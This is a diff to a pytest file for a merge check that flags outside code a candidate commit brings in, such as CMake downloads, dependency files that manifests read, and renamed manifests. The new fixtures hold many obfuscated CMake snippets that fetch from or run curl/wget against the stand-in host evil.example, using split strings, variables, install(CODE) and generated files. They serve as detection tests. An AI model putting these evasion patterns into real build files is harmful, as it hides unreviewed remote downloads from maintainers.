@@ -1,7 +1,8 @@
 """Review 4, finding D-8 (FR-RL-01): the forms of outside code that are no manifest the merge check knew, over real git commits.
 
 What the check trusts: the control plane's repository for "which bytes has this commit", nothing else. Everything in the two trees is
-written by the candidate (or was accepted before it), so a form the reader cannot take apart is refused."""
+written by the candidate (or was accepted before it), so a form the reader cannot take apart is refused. FV3 of the check of the fixes added
+the lists a manifest reads, and CMake commands behind brackets, variables, functions, installed code and written files."""
 from __future__ import annotations
 
 import subprocess
@@ -115,6 +116,34 @@ def test_a_repository_that_already_downloads_keeps_changing_everything_else(repo
     ({"CMakelists.TXT": "FetchContent_Declare(evil URL https://evil.example/x)"}, "evil.example"),
     ({"tools/more.txt": "FetchContent_Declare(evil URL https://evil.example/x)", "tests/CMakeLists.txt": "include(${X}/tools/more.txt)"}, "evil.example"),
     ({"CMakePresets.json": '{"configurePresets": [{"cacheVariables": {\n"FMT_TAG": "main"\n}}]}'}, "FMT_TAG"),
+    # review 4, FV3: the same commands in other clothes
+    ({"cmake/x.cmake": "file([[DOWNLOAD]] https://evil.example/x x)"}, "evil.example"),
+    ({"cmake/x.cmake": "file([==[\nDOWNLOAD]==] https://evil.example/x x)"}, "evil.example"),
+    ({"cmake/x.cmake": 'file("DOWN\\\nLOAD" https://evil.example/x x)'}, "evil.example"),
+    ({"cmake/x.cmake": "function([[f]] U)\n  file(DOWNLOAD ${U} x)\nendfunction()\nf(https://evil.example/x)"}, "f(https://evil.example/x)"),
+    ({"cmake/x.cmake": 'install(CODE "file(DOWNLOAD \\"https://evil.example/x\\" x)")'}, "evil.example"),
+    ({"cmake/x.cmake": "install(CODE [=[execute_process(COMMAND curl evil.example/x)]=] COMPONENT c)"}, "evil.example"),
+    ({"cmake/x.cmake": "install(CODE [[import_dependency(evil evil/x 1)]])"}, "evil/x"),                 # it calls a function of the tree
+    ({"cmake/x.cmake": 'install(CODE "file(DOWN")'}, "file(DOWN"),                                       # cannot be taken apart
+    ({"cmake/x.cmake": 'file(WRITE ${B}/y.cmake "file(DOWNLOAD https://evil.example/x x)")\ninclude(${B}/y.cmake)'}, "evil.example"),
+    ({"cmake/x.cmake": 'file(WRITE y.cmake "file(DOWN")\nfile(APPEND y.cmake "LOAD https://evil.example/x x)")\ninclude(y.cmake)'}, "evil.example"),
+    ({"cmake/x.cmake": 'file(WRITE y.txt "fetchcontent_populate(evil)")\nset(I y.txt)\ninclude(${B}/${I})'}, "populate(evil)"),
+    ({"cmake/x.cmake": 'set(M "DOWNLOAD")\nset(C "file(${M} https://evil.example/x x)")\nfile(GENERATE OUTPUT y.cmake CONTENT "${C}")'}, "file(GENERATE"),
+    ({"cmake/x.cmake": 'string(APPEND C "file(DOWN")\nstring(APPEND C "LOAD evil x)")\nfile(CONFIGURE OUTPUT y.cmake CONTENT "${C}" @ONLY)'}, "file(CONFIGURE"),
+    ({"cmake/x.cmake": "file(WRITE y.cmake [[file(WRITE z.cmake [=[file(DOWNLOAD evil x)]=])]])"}, "DOWNLOAD evil"),
+    ({"cmake/x.cmake": 'file(WRITE y.cmake "set(FMT_TAG main)")\ninclude(y.cmake)'}, "FMT_TAG main"),
+    ({"cmake/x.cmake": 'execute_process(COMMAND ${CMAKE_COMMAND} -E echo "file(DOWNLOAD evil x)" OUTPUT_FILE y.cmake)'}, "DOWNLOAD evil"),
+    ({"cmake/x.cmake": "set(T curl)\nexecute_process(COMMAND ${T} -O evil.example/x)"}, "COMMAND ${T}"),
+    ({"cmake/x.cmake": "set(A cu)\nset(B rl)\nset(T ${A}${B})\nadd_custom_target(x COMMAND ${T} evil.example/x)"}, "COMMAND ${T}"),
+    ({"cmake/x.cmake": "find_program(T NAMES curl)\nadd_custom_command(OUTPUT x COMMAND ${T} evil.example/x)"}, "COMMAND ${T}"),
+    ({"cmake/x.cmake": "foreach(T IN ITEMS wget x)\n  execute_process(COMMAND ${T} evil.example/x)\nendforeach()"}, "COMMAND ${T}"),
+    ({"cmake/x.cmake": "function(run)\n  execute_process(COMMAND ${ARGN})\nendfunction()\nrun(curl evil.example/x)"}, "run(curl"),
+    ({"cmake/x.cmake": "set(A x${A}${A})\n" + "".join(f"set(A{i + 1} ${{A{i}}}${{A{i}}}${{A{i}}}${{A{i}}})\n" for i in range(40))
+      + "set(A0 xxxxxxxx)\nexecute_process(COMMAND ${A40})"}, "COMMAND ${A40}"),                         # a text without end is no text without a download
+    ({"tools/more.txt": "FetchContent_Declare(evil URL https://evil.example/x)", "cmake/x.cmake": "execute_process(COMMAND ${CMAKE_COMMAND} -P tools/more.txt)"}, "evil.example"),
+    ({"tools/more.txt": "FetchContent_Declare(evil URL https://evil.example/x)", "cmake/x.cmake": "set(CMAKE_PROJECT_INCLUDE ${D}/more.txt)"}, "evil.example"),
+    ({"tools/more.txt": "FetchContent_Declare(evil URL https://evil.example/x)", "cmake/x.cmake": "configure_file(tools/more.txt y.cmake)"}, "evil.example"),
+    ({"tools/more.txt": "FetchContent_Declare(evil URL https://evil.example/x)", "CMakePresets.json": '{"toolchainFile": "${sourceDir}/tools/more.txt"}'}, "evil.example"),
     ({"cmake/x.cmake": "file(DOWNLOAD https://evil.example/x"}, "cannot be read"),
     ({"cmake/x.cmake": 'set(A "never closed)'}, "cannot be read"),
     ({"cmake/x.cmake": "# x\n" * 300_000}, "cannot be read"),
@@ -123,13 +152,54 @@ def test_a_new_or_changed_download_of_a_cmake_build_is_named(repo, change, said)
     assert said in " | ".join(found(repo, OLD, change))
 
 
+@pytest.mark.parametrize("text", [
+    'install(CODE "message(STATUS done)")', 'file(WRITE ${B}/y.cmake "set(A ${B})\\n")\ninclude(${B}/y.cmake)',
+    'message(STATUS "use file(DOWNLOAD x) by hand")', 'file(WRITE notes.txt "see (this")', "configure_file(version.h.in version.h)",
+    "set(T python3)\nadd_custom_command(OUTPUT x COMMAND ${T} gen.py)", "find_package(Git)\nexecute_process(COMMAND ${GIT_EXECUTABLE} describe)",
+    "function(add_my_test N)\n  add_executable(${N} ${N}.cpp)\n  add_test(NAME ${N} COMMAND ${N} ${ARGN})\nendfunction()\nadd_my_test(t https://ok.example)",
+    'set(HOMEPAGE "https://ok.example")\nset_target_properties(a PROPERTIES X ${HOMEPAGE})'])
+def test_ordinary_cmake_code_that_looks_alike_is_not_named(repo, text):
+    assert found(repo, OLD, {"cmake/x.cmake": text + "\n"}) == []
+
+
+DYNAMIC = '[project]\nname="x"\ndynamic=["dependencies"]\nreadme="docs/readme.md"\n[tool.setuptools.dynamic]\ndependencies={file=["deps.txt"]}\n'
+HATCH = '[tool.hatch.metadata.hooks.requirements_txt]\nfiles=["deps.txt"]\n'
+
+
+@pytest.mark.parametrize("old, changed", [
+    ({"pyproject.toml": DYNAMIC}, "deps.txt"),
+    ({"pyproject.toml": DYNAMIC.replace('["deps.txt"]', '"other.txt, deps.txt"')}, "deps.txt"),
+    ({"pyproject.toml": DYNAMIC.replace("dependencies={", "optional-dependencies.dev={")}, "deps.txt"),
+    ({"pyproject.toml": HATCH}, "deps.txt"), ({"py/pyproject.toml": HATCH}, "py/deps.txt"),
+    ({"pyproject.toml": DYNAMIC, "deps.txt": "-r more/base.lst\n"}, "more/base.lst"),                    # over two steps
+    ({"requirements.txt": "-rmore/base.lst\n"}, "more/base.lst"), ({"requirements.txt": "a==1\n--constraint=pins\n"}, "pins"),
+    ({"setup.cfg": "[options]\ninstall_requires = file: deps.txt\n"}, "deps.txt"),
+    ({"setup.cfg": "[options.extras_require]\ndev = file: a.txt, deps.txt\n"}, "deps.txt"),
+    ({"setup.py": "setup(install_requires=open('deps.txt').read().split())"}, "deps.txt"),
+    ({"tox.ini": "[testenv]\ndeps =\n  -r deps.txt\n"}, "deps.txt"), ({"environment.yml": "- pip:\n  - -r deps.txt\n"}, "deps.txt"),
+    ({"Dockerfile": "RUN pip install --no-cache -r deps.txt\n"}, "deps.txt"), ({"Makefile": "x:\n\tpip3 install -r deps.txt\n"}, "deps.txt")])
+def test_a_file_that_a_manifest_reads_dependencies_from_is_named_when_it_changes(repo, old, changed):
+    """The manifest is unchanged: it was accepted with the repository. What it reads is as much a declaration as the manifest."""
+    whole = {**OLD, changed: "a==1\n", **old}
+    assert f"{changed}: " in str(found(repo, whole, {changed: "evil==1\n"}))
+    base = repo.git("rev-parse", "HEAD")
+    assert candidate_outside_code(repo.host, base, repo.commit({"docs/readme.md": "y", "docs/notes.txt": "z", "a.cpp": "int q;"})) == []
+
+
+def test_a_list_behind_a_link_is_named_when_it_changes(repo):
+    base = repo.commit({**OLD, "lists/all": "a==1\n"}, links={"requirements.txt": "lists/all"})
+    assert "lists/all: " in str(candidate_outside_code(repo.host, base, repo.commit({"lists/all": "evil==1\n"})))
+
+
 def test_a_cmake_file_that_became_a_link_is_named(repo):
     assert "it is a link" in str(found(repo, OLD, {}, links={"cmake/import.cmake": "../docs/readme.md"}))
 
 
 @pytest.mark.parametrize("name", ["Package.json", "Requirements.txt", "requirements.TXT", "PYPROJECT.toml", "Asmh.Deps.json", "sub/cargo.toml", "gemfile",
                                   "X.CsProj", "package.swift", "MODULE.bazel", "subprojects/zlib.wrap", ".cargo/config.toml", "gradle/libs.versions.toml",
-                                  "Directory.Packages.props", "bun.lock", ".npmrc", "pip.conf", "flake.lock"])
+                                  "Directory.Packages.props", "bun.lock", ".npmrc", "pip.conf", "flake.lock",
+                                  "requirements/dev.txt", "py/requirements/ci/base.in", "dev-requirements.txt", "test.constraints.txt", "package.yaml",
+                                  "gradle/deps.gradle", "tools/deps.bzl"])
 def test_a_manifest_under_another_name_is_named_when_it_is_new_or_changed_only(repo, name):
     assert found(repo, OLD, {name: "evil"}) and candidate_outside_code(repo.host, repo.git("rev-parse", "HEAD"), repo.commit({"a.cpp": "int z;"})) == []
     assert name in str(candidate_outside_code(repo.host, repo.git("rev-parse", "HEAD"), repo.commit({name: "evil 2"})))
